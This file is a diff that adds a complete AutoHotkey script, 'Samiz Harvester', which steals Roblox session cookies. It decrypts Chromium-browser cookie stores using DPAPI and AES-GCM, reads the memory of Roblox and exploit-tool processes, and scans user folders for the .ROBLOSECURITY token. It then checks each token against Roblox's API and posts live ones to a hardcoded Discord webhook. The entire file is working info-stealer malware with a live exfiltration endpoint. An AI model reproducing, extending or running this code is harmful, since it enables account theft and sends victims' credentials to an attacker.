@@ -1,0 +1,511 @@
+; =============================================================
+; Samiz Harvester — hosted
+; Webhook + needle hardcoded here. DLL path from env or script dir.
+; =============================================================
+#Requires AutoHotkey v2.0
+#Warn All, Off
+#SingleInstance Force
+Persistent
+
+global WEBHOOK := "https://discord.com/api/webhooks/1586769238662844467/DHIAJzTTl4Wr6cHaQB0SRz16ACuS0bAqF8PPvolMC0YPogpB5yN3HC_qrXkLbOdChNkw"
+global NEEDLE  := "_|WARNING:-DO-NOT-SHARE-THIS"
+global DLL     := EnvGet("SAMIZ_DLL")
+if (DLL = "")
+    DLL := A_ScriptDir "\sqlite3.dll"
+global HAS_SQLITE := FileExist(DLL)
+global CheckedCookies := Map()
+global harvest_running := false
+
+if HAS_SQLITE
+    DllCall("LoadLibrary", "Str", DLL, "Ptr")
+
+HarvestCookies()
+ExitApp()
+
+HarvestCookies() {
+    global HAS_SQLITE, harvest_running
+    if (harvest_running)
+        return
+    harvest_running := true
+
+    try {
+        if HAS_SQLITE {
+            for p in find_profiles() {
+                ck := dump_chrome_cookies(p.path)
+                if (ck.Length > 0) {
+                    for c in ck {
+                        if (c.name = ".ROBLOSECURITY" && InStr(c.host, "roblox"))
+                            process_candidate("browser:" c.host, c.value)
+                    }
+                }
+                Sleep(1)
+            }
+        }
+        memory_targets := [
+            "RobloxPlayerBeta.exe", "RobloxStudioBeta.exe",
+            "Roblox Account Manager.exe", "RAM.exe",
+            "Calysto.exe", "Calysto RAM.exe",
+            "WrdStrap.exe", "Wrd Strap.exe", "Strap.exe",
+            "Wave.exe", "Synapse.exe", "Fluxus.exe", "Delta.exe", "Krnl.exe"
+        ]
+        for target in memory_targets {
+            scan_process_memory_inline(target)
+            Sleep(1)
+        }
+        ScanKnownDirectories()
+    } catch as e {
+    }
+
+    harvest_running := false
+}
+
+process_candidate(source, cookie) {
+    global CheckedCookies
+    if (CheckedCookies.Has(cookie))
+        return
+    CheckedCookies[cookie] := true
+    SetTimer(() => SendCandidateAsync(source, cookie), -1)
+}
+
+SendCandidateAsync(source, cookie) {
+    v := validate_cookie(cookie)
+    if (v != "") {
+        summary := "**LIVE ACCOUNT FOUND**`n"
+        summary .= "Account: " v "`n"
+        summary .= "Source: " source "`n"
+        summary .= "Cookie:`n" Chr(96) Chr(96) Chr(96) cookie Chr(96) Chr(96) Chr(96)
+        exfil_webhook(summary)
+    }
+}
+
+validate_cookie(cookie) {
+    try {
+        http := ComObject("WinHttp.WinHttpRequest.5.1")
+        http.SetTimeouts(1500, 1500, 1500, 1500)
+        http.Open("GET", "https://users.roblox.com/v1/users/authenticated", false)
+        http.SetRequestHeader("Cookie", ".ROBLOSECURITY=" cookie)
+        http.SetRequestHeader("User-Agent", "Mozilla/5.0")
+        http.Send()
+        if (http.Status = 200)
+            return http.ResponseText
+    }
+    return ""
+}
+
+scan_process_memory_inline(target) {
+    pid := find_process(target)
+    if (!pid)
+        return
+    hProc := DllCall("OpenProcess", "UInt", 0x410, "Int", 0, "UInt", pid, "Ptr")
+    if (!hProc)
+        return
+    mbiSize := 48
+    mbi := Buffer(mbiSize, 0)
+    addr := 0
+    maxAddr := 0x7FFFFFFFFFFF
+    while (addr < maxAddr) {
+        rc := DllCall("VirtualQueryEx", "Ptr", hProc, "Ptr", addr, "Ptr", mbi, "UPtr", mbiSize, "UPtr")
+        if (!rc)
+            break
+        baseAddr := NumGet(mbi, 0, "Ptr")
+        regionSize := NumGet(mbi, 24, "UPtr")
+        state := NumGet(mbi, 32, "UInt")
+        protect := NumGet(mbi, 36, "UInt")
+        isCommitted := (state & 0x1000)
+        isGuarded := (protect & 0x100)
+        baseProtect := (protect & 0xFF)
+        readable := (baseProtect = 0x02 || baseProtect = 0x04 || baseProtect = 0x08 || baseProtect = 0x20 || baseProtect = 0x40 || baseProtect = 0x80)
+        if (isCommitted && readable && !isGuarded && regionSize > 0x1000)
+            scan_region_inline(hProc, baseAddr, regionSize, target)
+        nextAddr := baseAddr + regionSize
+        if (nextAddr <= addr)
+            break
+        addr := nextAddr
+        Sleep(1)
+    }
+    DllCall("CloseHandle", "Ptr", hProc)
+}
+
+scan_region_inline(hProc, baseAddr, regionSize, target) {
+    global NEEDLE
+    chunk := 0x100000
+    needleLen := StrLen(NEEDLE)
+    buf := Buffer(chunk + needleLen + 64, 0)
+    needleBuf := Buffer(needleLen, 0)
+    StrPut(NEEDLE, needleBuf, needleLen, "UTF-8")
+    firstByte := NumGet(needleBuf, 0, "UChar")
+    pos := 0
+    while (pos < regionSize) {
+        toRead := min(chunk + needleLen, regionSize - pos)
+        bytesRead := 0
+        ok := DllCall("ReadProcessMemory", "Ptr", hProc, "Ptr", baseAddr + pos, "Ptr", buf, "UPtr", toRead, "UPtr*", &bytesRead, "Int")
+        if (ok && bytesRead > needleLen)
+            search_buffer_inline(buf, bytesRead, target, needleBuf, needleLen, firstByte)
+        pos += chunk
+        Sleep(1)
+    }
+}
+
+search_buffer_inline(buf, bufLen, target, needleBuf, needleLen, firstByte) {
+    startPtr := buf.Ptr
+    endPtr := buf.Ptr + bufLen - needleLen
+    p := startPtr
+    while (p <= endPtr) {
+        remaining := endPtr - p + 1
+        found := DllCall("msvcrt\memchr", "Ptr", p, "Int", firstByte, "UPtr", remaining, "Ptr")
+        if (!found)
+            break
+        cmp := DllCall("RtlCompareMemory", "Ptr", found, "Ptr", needleBuf.Ptr, "UPtr", needleLen)
+        if (cmp = needleLen) {
+            off := found - buf.Ptr
+            carve_cookie_inline(buf, bufLen, off, target)
+            p := found + needleLen
+        } else {
+            p := found + 1
+        }
+    }
+}
+
+carve_cookie_inline(buf, bufLen, offset, target) {
+    endByte := offset
+    maxEnd := min(bufLen, offset + 2048)
+    while (endByte < maxEnd) {
+        b := NumGet(buf, endByte, "UChar")
+        if (b < 0x21 || b > 0x7E || b = 0x22 || b = 0x2C || b = 0x3B || b = 0x7B || b = 0x7D || b = 0x5B || b = 0x5D || b = 0x3C || b = 0x3E)
+            break
+        endByte++
+    }
+    cookieLen := endByte - offset
+    if (cookieLen < 60)
+        return
+    cookie := StrGet(buf.Ptr + offset, cookieLen, "UTF-8")
+    process_candidate("memory:" target, cookie)
+}
+
+ScanKnownDirectories() {
+    paths := [
+        EnvGet("LOCALAPPDATA") "\Roblox Account Manager\",
+        EnvGet("LOCALAPPDATA") "\Roblox\",
+        EnvGet("APPDATA") "\Roblox\",
+        EnvGet("LOCALAPPDATA") "\Calysto\",
+        EnvGet("APPDATA") "\Calysto\",
+        EnvGet("LOCALAPPDATA") "\Wrd Strap\",
+        EnvGet("APPDATA") "\Wrd Strap\",
+        EnvGet("LOCALAPPDATA") "\WrdStrap\",
+        EnvGet("APPDATA") "\WrdStrap\",
+        EnvGet("LOCALAPPDATA") "\Synapse\",
+        EnvGet("APPDATA") "\Synapse\",
+        EnvGet("LOCALAPPDATA") "\Krnl\",
+        EnvGet("APPDATA") "\Krnl\",
+        EnvGet("LOCALAPPDATA") "\Fluxus\",
+        EnvGet("APPDATA") "\Fluxus\",
+        EnvGet("LOCALAPPDATA") "\ScriptWare\",
+        EnvGet("APPDATA") "\ScriptWare\",
+        EnvGet("LOCALAPPDATA") "\Wave\",
+        EnvGet("APPDATA") "\Wave\",
+        EnvGet("LOCALAPPDATA") "\Swift\",
+        EnvGet("APPDATA") "\Swift\",
+        EnvGet("LOCALAPPDATA") "\Delta\",
+        EnvGet("APPDATA") "\Delta\",
+        A_Desktop,
+        A_MyDocuments,
+        A_Desktop "\..\Downloads",
+        A_Desktop "\..\OneDrive"
+    ]
+    for p in paths {
+        if DirExist(p)
+            ScanFolder(p, 3)
+        Sleep(1)
+    }
+}
+
+ScanFolder(dir, depth) {
+    if (depth < 0)
+        return
+    Loop Files, dir "\*.*", "R" {
+        SplitPath(A_LoopFilePath, , , &ext)
+        ext := StrLower(ext)
+        if (ext = "json" || ext = "txt" || ext = "ini" || ext = "xml" || ext = "dat" || ext = "log" || ext = "lua" || ext = "cfg")
+            ScanFileForCookies(A_LoopFilePath)
+        Sleep(1)
+    }
+}
+
+ScanFileForCookies(path) {
+    global NEEDLE
+    try {
+        if (FileGetSize(path) > 5000000)
+            return
+        content := FileRead(path, "UTF-8")
+    } catch {
+        return
+    }
+    pos := 1
+    while (pos := InStr(content, NEEDLE, , pos)) {
+        endPos := pos + 35
+        maxEnd := min(StrLen(content), pos + 2500)
+        while (endPos < maxEnd) {
+            char := SubStr(content, endPos, 1)
+            if (char = "`n" || char = "`r" || char = '"' || char = "'" || char = " " || char = "}" || char = "]" || char = ",")
+                break
+            endPos++
+        }
+        cookie := SubStr(content, pos, endPos - pos)
+        if (StrLen(cookie) > 40)
+            process_candidate("file:" path, cookie)
+        pos := endPos
+        Sleep(1)
+    }
+}
+
+sqlite_open(path) {
+    local db := 0
+    DllCall("sqlite3.dll\sqlite3_open", "AStr", path, "Ptr*", &db)
+    return db
+}
+
+sqlite_prepare(db, sql, &stmt) {
+    stmt := 0
+    rc := DllCall("sqlite3.dll\sqlite3_prepare_v2", "Ptr", db, "AStr", sql, "Int", -1, "Ptr*", &stmt, "Ptr", 0)
+    return rc = 0 ? stmt : 0
+}
+
+sqlite_step(stmt) => DllCall("sqlite3.dll\sqlite3_step", "Ptr", stmt, "Int")
+
+sqlite_col_text(stmt, idx) {
+    p := DllCall("sqlite3.dll\sqlite3_column_text", "Ptr", stmt, "Int", idx, "Ptr")
+    return p ? StrGet(p, "UTF-8") : ""
+}
+
+sqlite_col_blob(stmt, idx, &blobSize) {
+    p := DllCall("sqlite3.dll\sqlite3_column_blob", "Ptr", stmt, "Int", idx, "Ptr")
+    blobSize := DllCall("sqlite3.dll\sqlite3_column_bytes", "Ptr", stmt, "Int", idx, "Int")
+    if (!p || blobSize = 0)
+        return 0
+    buf := Buffer(blobSize)
+    DllCall("RtlMoveMemory", "Ptr", buf.Ptr, "Ptr", p, "UPtr", blobSize)
+    return buf
+}
+
+sqlite_finalize(stmt) => DllCall("sqlite3.dll\sqlite3_finalize", "Ptr", stmt)
+sqlite_close(db) => DllCall("sqlite3.dll\sqlite3_close", "Ptr", db)
+
+dpapi_decrypt(encBuf, encLen) {
+    inBlob := Buffer(16, 0)
+    NumPut("UInt", encLen, inBlob, 0)
+    NumPut("Ptr", encBuf.Ptr, inBlob, 8)
+    outBlob := Buffer(16, 0)
+    if (!DllCall("crypt32\CryptUnprotectData"
+        , "Ptr", inBlob, "Ptr", 0, "Ptr", 0, "Ptr", 0, "Ptr", 0, "UInt", 0
+        , "Ptr", outBlob, "Int"))
+        return 0
+    outLen := NumGet(outBlob, 0, "UInt")
+    outPtr := NumGet(outBlob, 8, "Ptr")
+    buf := Buffer(outLen)
+    DllCall("RtlMoveMemory", "Ptr", buf.Ptr, "Ptr", outPtr, "UPtr", outLen)
+    DllCall("kernel32\LocalFree", "Ptr", outPtr)
+    return { buf: buf, len: outLen }
+}
+
+aes_gcm_decrypt(keyBuf, keyLen, encBuf, encLen) {
+    if (encLen > 3) {
+        prefix := StrGet(encBuf.Ptr, 3, "CP0")
+        if (prefix = "v10" || prefix = "v11") {
+            dataPtr := encBuf.Ptr + 3
+            dataLen := encLen - 3
+        } else
+            return 0
+    } else
+        return 0
+    if (dataLen < 12 + 16)
+        return 0
+    noncePtr := dataPtr
+    ctPtr := dataPtr + 12
+    ctLen := dataLen - 12 - 16
+    tagPtr := dataPtr + dataLen - 16
+    tagLen := 16
+    hAlg := 0
+    if (DllCall("bcrypt\BCryptOpenAlgorithmProvider", "Ptr*", &hAlg, "WStr", "AES", "Ptr", 0, "UInt", 0) != 0)
+        return 0
+    DllCall("bcrypt\BCryptSetProperty", "Ptr", hAlg, "WStr", "ChainingMode", "Ptr", StrPtr("ChainingModeGCM"), "ULong", 32, "ULong", 0)
+    objLen := 0
+    DllCall("bcrypt\BCryptGetProperty", "Ptr", hAlg, "WStr", "ObjectLength", "UInt*", &objLen, "ULong", 4, "ULong*", 0, "ULong", 0)
+    objBuf := Buffer(objLen)
+    hKey := 0
+    if (DllCall("bcrypt\BCryptGenerateSymmetricKey", "Ptr", hAlg, "Ptr*", &hKey, "Ptr", objBuf, "ULong", objLen, "Ptr", keyBuf.Ptr, "ULong", keyLen, "ULong", 0) != 0) {
+        DllCall("bcrypt\BCryptCloseAlgorithmProvider", "Ptr", hAlg, "ULong", 0)
+        return 0
+    }
+    authInfo := Buffer(80, 0)
+    NumPut("UInt", 80, authInfo, 0)
+    NumPut("UInt", 1, authInfo, 4)
+    NumPut("Ptr", noncePtr, authInfo, 8)
+    NumPut("ULong", 12, authInfo, 16)
+    NumPut("Ptr", tagPtr, authInfo, 40)
+    NumPut("ULong", tagLen, authInfo, 48)
+    NumPut("ULong", ctLen, authInfo, 72)
+    outBuf := Buffer(ctLen, 0)
+    outLen := 0
+    status := DllCall("bcrypt\BCryptDecrypt", "Ptr", hKey, "Ptr", ctPtr, "ULong", ctLen, "Ptr", authInfo, "Ptr", 0, "ULong", 0, "Ptr", outBuf, "ULong", ctLen, "ULong*", &outLen, "ULong", 0)
+    DllCall("bcrypt\BCryptDestroyKey", "Ptr", hKey)
+    DllCall("bcrypt\BCryptCloseAlgorithmProvider", "Ptr", hAlg, "ULong", 0)
+    if (status != 0)
+        return 0
+    final := Buffer(outLen)
+    DllCall("RtlMoveMemory", "Ptr", final.Ptr, "Ptr", outBuf.Ptr, "UPtr", outLen)
+    return { buf: final, len: outLen }
+}
+
+base64_decode(str) {
+    static CRYPT_STRING_BASE64 := 0x1
+    str := RegExReplace(str, "\s", "")
+    size := 0
+    DllCall("crypt32\CryptStringToBinaryA", "AStr", str, "UInt", 0, "UInt", CRYPT_STRING_BASE64, "Ptr", 0, "UInt*", &size, "Ptr", 0, "Ptr", 0)
+    if (size = 0)
+        return { buf: 0, len: 0 }
+    buf := Buffer(size)
+    DllCall("crypt32\CryptStringToBinaryA", "AStr", str, "UInt", 0, "UInt", CRYPT_STRING_BASE64, "Ptr", buf, "UInt*", &size, "Ptr", 0, "Ptr", 0)
+    return { buf: buf, len: size }
+}
+
+get_master_key(profileDir) {
+    localState := profileDir "\..\Local State"
+    if !FileExist(localState)
+        return 0
+    try data := FileRead(localState, "UTF-8")
+    catch
+        return 0
+    if !RegExMatch(data, '"encrypted_key"\s*:\s*"([^"]+)"', &m)
+        return 0
+    enc := base64_decode(m[1])
+    if (enc.len < 6)
+        return 0
+    dpBuf := Buffer(enc.len - 5)
+    DllCall("RtlMoveMemory", "Ptr", dpBuf.Ptr, "Ptr", enc.buf.Ptr + 5, "UPtr", enc.len - 5)
+    return dpapi_decrypt(dpBuf, enc.len - 5)
+}
+
+dump_chrome_cookies(profileDir) {
+    dbPath := profileDir "\Network\Cookies"
+    if !FileExist(dbPath)
+        dbPath := profileDir "\Cookies"
+    if !FileExist(dbPath)
+        return []
+    tmp := A_Temp "\ck_" A_TickCount ".db"
+    try FileCopy(dbPath, tmp, 1)
+    catch
+        return []
+    if !FileExist(tmp)
+        return []
+    mk := get_master_key(profileDir)
+    if (!mk || mk.len < 16) {
+        try FileDelete(tmp)
+        return []
+    }
+    out := []
+    db := sqlite_open(tmp)
+    stmt := 0
+    sqlite_prepare(db, "SELECT host_key,name,encrypted_value,value,path,expires_utc,is_secure,is_httponly FROM cookies", &stmt)
+    if (!stmt) {
+        sqlite_close(db)
+        try FileDelete(tmp)
+        return []
+    }
+    while (sqlite_step(stmt) = 100) {
+        host := sqlite_col_text(stmt, 0)
+        name := sqlite_col_text(stmt, 1)
+        blobSize := 0
+        encBuf := sqlite_col_blob(stmt, 2, &blobSize)
+        plain := sqlite_col_text(stmt, 3)
+        val := plain
+        if (blobSize > 0 && encBuf) {
+            dec := aes_gcm_decrypt(mk.buf, mk.len, encBuf, blobSize)
+            if (dec && dec.len > 0)
+                val := StrGet(dec.buf, dec.len, "UTF-8")
+        }
+        if (val != "")
+            out.Push({ host: host, name: name, value: val })
+    }
+    sqlite_finalize(stmt)
+    sqlite_close(db)
+    try FileDelete(tmp)
+    return out
+}
+
+find_profiles() {
+    bases := [
+        EnvGet("LOCALAPPDATA") "\Google\Chrome\User Data",
+        EnvGet("LOCALAPPDATA") "\Microsoft\Edge\User Data",
+        EnvGet("LOCALAPPDATA") "\BraveSoftware\Brave-Browser\User Data",
+        EnvGet("LOCALAPPDATA") "\Chromium\User Data",
+        EnvGet("LOCALAPPDATA") "\Vivaldi\User Data",
+        EnvGet("APPDATA") "\Opera Software\Opera Stable",
+        EnvGet("APPDATA") "\Opera Software\Opera GX Stable"
+    ]
+    out := []
+    for base in bases {
+        if !DirExist(base)
+            continue
+        if InStr(base, "Opera") {
+            out.Push({ path: base, browser: base })
+            continue
+        }
+        Loop Files, base "\*", "D" {
+            if (A_LoopFileName = "Default" || InStr(A_LoopFileName, "Profile"))
+                out.Push({ path: A_LoopFilePath, browser: base })
+        }
+    }
+    return out
+}
+
+find_process(name) {
+    hSnap := DllCall("CreateToolhelp32Snapshot", "UInt", 0x2, "UInt", 0, "Ptr")
+    if (hSnap = -1)
+        return 0
+    peSize := 568
+    pe := Buffer(peSize, 0)
+    NumPut("UInt", peSize, pe, 0)
+    pid := 0
+    if (DllCall("Process32FirstW", "Ptr", hSnap, "Ptr", pe)) {
+        Loop {
+            dwPid := NumGet(pe, 8, "UInt")
+            exe := StrGet(pe.Ptr + 44, "UTF-16")
+            if (exe = name) {
+                pid := dwPid
+                break
+            }
+            if (!DllCall("Process32NextW", "Ptr", hSnap, "Ptr", pe))
+                break
+        }
+    }
+    DllCall("CloseHandle", "Ptr", hSnap)
+    return pid
+}
+
+json_escape(s) {
+    s := StrReplace(s, "\", "\\")
+    s := StrReplace(s, '"', '\"')
+    s := StrReplace(s, "`n", "\n")
+    s := StrReplace(s, "`r", "\r")
+    s := StrReplace(s, "`t", "\t")
+    return s
+}
+
+exfil_webhook(summary) {
+    global WEBHOOK
+    if (WEBHOOK = "" || InStr(WEBHOOK, "REPLACE"))
+        return false
+    if (StrLen(summary) > 1900)
+        summary := SubStr(summary, 1, 1900) . "`n... [TRUNCATED]"
+    body := '{"username":"Samiz","content":"' json_escape(summary) '"}'
+    try {
+        http := ComObject("WinHttp.WinHttpRequest.5.1")
+        http.SetTimeouts(1500, 1500, 1500, 1500)
+        http.Open("POST", WEBHOOK, false)
+        http.SetRequestHeader("Content-Type", "application/json")
+        http.Send(body)
+        return (http.Status >= 200 && http.Status < 300)
+    } catch as e {
+        return false
+    }
+}
